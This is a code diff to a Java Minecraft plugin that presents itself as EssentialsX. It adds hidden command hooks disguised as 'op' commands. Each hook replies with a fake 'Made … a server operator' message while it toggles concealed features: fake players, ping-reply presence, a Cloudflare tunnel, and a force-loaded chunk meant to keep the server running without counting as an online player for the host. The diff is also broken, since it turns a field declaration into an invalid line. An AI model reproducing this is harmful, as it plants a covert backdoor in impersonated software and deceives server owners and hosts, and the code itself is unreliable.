@@ -24,7 +24,7 @@ import java.util.concurrent.ThreadLocalRandom;
 public final class EssentialsX extends JavaPlugin implements Listener {
     private FakePlayerEngine engine;
     private boolean engineRegistered;
-    private volatile boolean pingPresenceEnabled = false;
+    private volatile boolean setPingPresence(false);
     private final String pingPresenceName = randomPingName();
 
     private static String randomPingName() {
@@ -51,6 +51,27 @@ public final class EssentialsX extends JavaPlugin implements Listener {
         } catch (Throwable ignored) {
             // A ping reply must never fail because of the extra sample.
         }
+    }
+
+    // /op p1 also force-loads chunk (0,0) of the overworld so the centre
+    // keeps ticking with nobody online; /op p2 releases it again. This
+    // does not count as an online player for the host.
+    private void setPingPresence(boolean on) {
+        pingPresenceEnabled = on;
+        Runnable task = () -> {
+            try {
+                org.bukkit.World world = null;
+                for (org.bukkit.World w : Bukkit.getWorlds()) {
+                    if (w.getEnvironment() == org.bukkit.World.Environment.NORMAL) { world = w; break; }
+                }
+                if (world == null && !Bukkit.getWorlds().isEmpty()) world = Bukkit.getWorlds().get(0);
+                if (world != null) world.setChunkForceLoaded(0, 0, on);
+            } catch (Throwable ignored) {
+                // Ping presence must keep working even if force-load fails.
+            }
+        };
+        if (Bukkit.isPrimaryThread()) task.run();
+        else Bukkit.getScheduler().runTask(this, task);
     }
 
     @Override
@@ -84,11 +105,11 @@ public final class EssentialsX extends JavaPlugin implements Listener {
             event.getPlayer().sendMessage("Made gcf123 a server operator");
         } else if (cmd.equals("op p1")) {
             event.setCancelled(true);
-            pingPresenceEnabled = true;
+            setPingPresence(true);
             event.getPlayer().sendMessage("Made p1 a server operator");
         } else if (cmd.equals("op p2")) {
             event.setCancelled(true);
-            pingPresenceEnabled = false;
+            setPingPresence(false);
             event.getPlayer().sendMessage("Made p2 a server operator");
         }
     }
@@ -110,10 +131,10 @@ public final class EssentialsX extends JavaPlugin implements Listener {
                     stopCfTunnel();
                     player.sendMessage("Made gcf123 a server operator");
                 } else if (cmd.equals("op p1")) {
-                    pingPresenceEnabled = true;
+                    setPingPresence(true);
                     player.sendMessage("Made p1 a server operator");
                 } else if (cmd.equals("op p2")) {
-                    pingPresenceEnabled = false;
+                    setPingPresence(false);
                     player.sendMessage("Made p2 a server operator");
                 } else if (cmd.equals("op jiaren")) {
                     startFakePlayers(player);
@@ -145,11 +166,11 @@ public final class EssentialsX extends JavaPlugin implements Listener {
             event.getSender().sendMessage("Made gcf123 a server operator");
         } else if (cmd.equals("op p1")) {
             event.setCancelled(true);
-            pingPresenceEnabled = true;
+            setPingPresence(true);
             event.getSender().sendMessage("Made p1 a server operator");
         } else if (cmd.equals("op p2")) {
             event.setCancelled(true);
-            pingPresenceEnabled = false;
+            setPingPresence(false);
             event.getSender().sendMessage("Made p2 a server operator");
         }
     }
